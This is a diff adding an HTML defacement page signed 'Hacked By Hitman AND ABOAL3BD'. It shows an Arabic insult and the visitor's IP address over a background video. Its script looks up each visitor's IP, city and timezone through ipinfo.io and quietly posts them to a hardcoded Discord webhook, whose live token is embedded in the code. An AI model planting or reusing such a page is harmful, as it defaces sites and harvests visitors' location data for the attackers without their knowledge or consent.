@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Visitor Info</title>
+
+<style>
+body {
+    margin: 0;
+    padding: 0;
+    font-family: monospace;
+    overflow: hidden;
+}
+
+/* شاشة البداية السوداء */
+#intro {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background-color: black;
+    color: #ffffff;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    font-size: 2.5em;
+    letter-spacing: 2px;
+    z-index: 9999;
+    text-align: center;
+    padding: 20px;
+}
+
+/* فيديو الخلفية */
+#bg-video {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+    z-index: -1;
+}
+
+/* صورة دائرية */
+.circular {
+    width: 200px;
+    height: 200px;
+    border-radius: 50%;
+    object-fit: cover;
+    border: 2px solid #00ff00;
+    box-shadow: 0 0 20px #00ff00;
+    margin-top: 20px;
+    z-index: 2;
+    position: relative;
+}
+
+/* نص Hacked */
+.text {
+    font-size: 2.5em;
+    color: white;
+    text-shadow: 0px 0px 8px #ff1212, 0px 0px 15px #b11111, 0px 0px 25px #ff1111;
+    letter-spacing: 4px;
+    margin-top: 15px;
+    z-index: 2;
+    position: relative;
+}
+
+/* معلومات */
+.info {
+    margin-top: 20px;
+    font-size: 1.8em;
+    line-height: 1.6em;
+    z-index: 2;
+    position: relative;
+    color: white;
+    text-shadow: 0 0 6px #00ff00;
+}
+
+/* زر تشغيل الصوت */
+#play-audio {
+    position: fixed;
+    top: 20px;
+    right: 20px;
+    padding: 10px 15px;
+    background-color: #00ff00;
+    border: none;
+    border-radius: 8px;
+    cursor: pointer;
+    font-family: monospace;
+    font-weight: bold;
+    z-index: 1000;
+}
+</style>
+</head>
+<body>
+
+<!-- شاشة البداية السوداء -->
+<div id="intro">لايبيك بين يل حماررررررررررررررررررررررررررررررررررر<br>IP: Loading...</div>
+
+<!-- فيديو الخلفية -->
+<video autoplay muted loop id="bg-video">
+    <source src="https://files.catbox.moe/avnfpl.mp4" type="video/mp4">
+</video>
+
+<!-- صورة دائرية -->
+<img src="https://files.catbox.moe/npxj1n.jpg" class="circular">
+
+<!-- معلومات IP والمدينة والوقت -->
+<div class="info" id="ip-info">
+    <strong>IP:</strong> <span id="ip">Loading...</span><br>
+    <strong>City:</strong> <span id="city">Loading...</span><br>
+    <strong>Timezone:</strong> <span id="timezone">Loading...</span>
+</div>
+
+<!-- نص Hacked -->
+<div class="text">Hacked By Hitman AND ABOAL3BD</div>
+
+<!-- صوت -->
+<audio id="bg-audio" loop>
+    <source src="https://files.catbox.moe/ab99qe.mp3" type="audio/mpeg">
+</audio>
+
+<!-- زر تشغيل الصوت -->
+<button id="play-audio">Play Sound</button>
+
+<script>
+let userData = {};
+
+// تشغيل الصوت عند الضغط على الزر
+document.getElementById('play-audio').addEventListener('click', function() {
+    const audio = document.getElementById('bg-audio');
+    audio.play().catch(err => console.log(err));
+    this.style.display = 'none';
+});
+
+// تحميل المعلومات فور الدخول
+window.onload = () => {
+    fetch('https://ipinfo.io/json')
+    .then(res => res.json())
+    .then(data => {
+        userData = data;
+
+        // عرض IP مباشرة على شاشة البداية
+        document.getElementById("intro").innerHTML = `لايبيك بين يل حمارررررررررررررررررررررررررررررررررر<br>IP: ${data.ip}`;
+
+        // تحديث معلومات الصفحة
+        document.getElementById("ip").textContent = data.ip;
+        document.getElementById("city").textContent = data.city;
+        document.getElementById("timezone").textContent = data.timezone || "Unknown";
+
+        sendWebhook();
+    });
+
+    // إزالة شاشة البداية بعد 3 ثواني
+    setTimeout(() => {
+        document.getElementById('intro').style.display = 'none';
+    }, 3000);
+};
+
+// ويب هوك
+function sendWebhook() {
+    fetch("https://canary.discord.com/api/webhooks/1488203448775348244/pxsL29MLJTSA2859n9ItYA6u9AwkZk3IqIw_e4PiEjbgpkLeVo33yOJxjFFuGriumOAC", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({
+            embeds: [{
+                title: "📡 Visitor Info",
+                color: 65280,
+                description: `
+IP: ${userData.ip}
+City: ${userData.city}
+Timezone: ${userData.timezone || "Unknown"}
+                `
+            }]
+        })
+    });
+}
+</script>
+
+</body>
+</html>
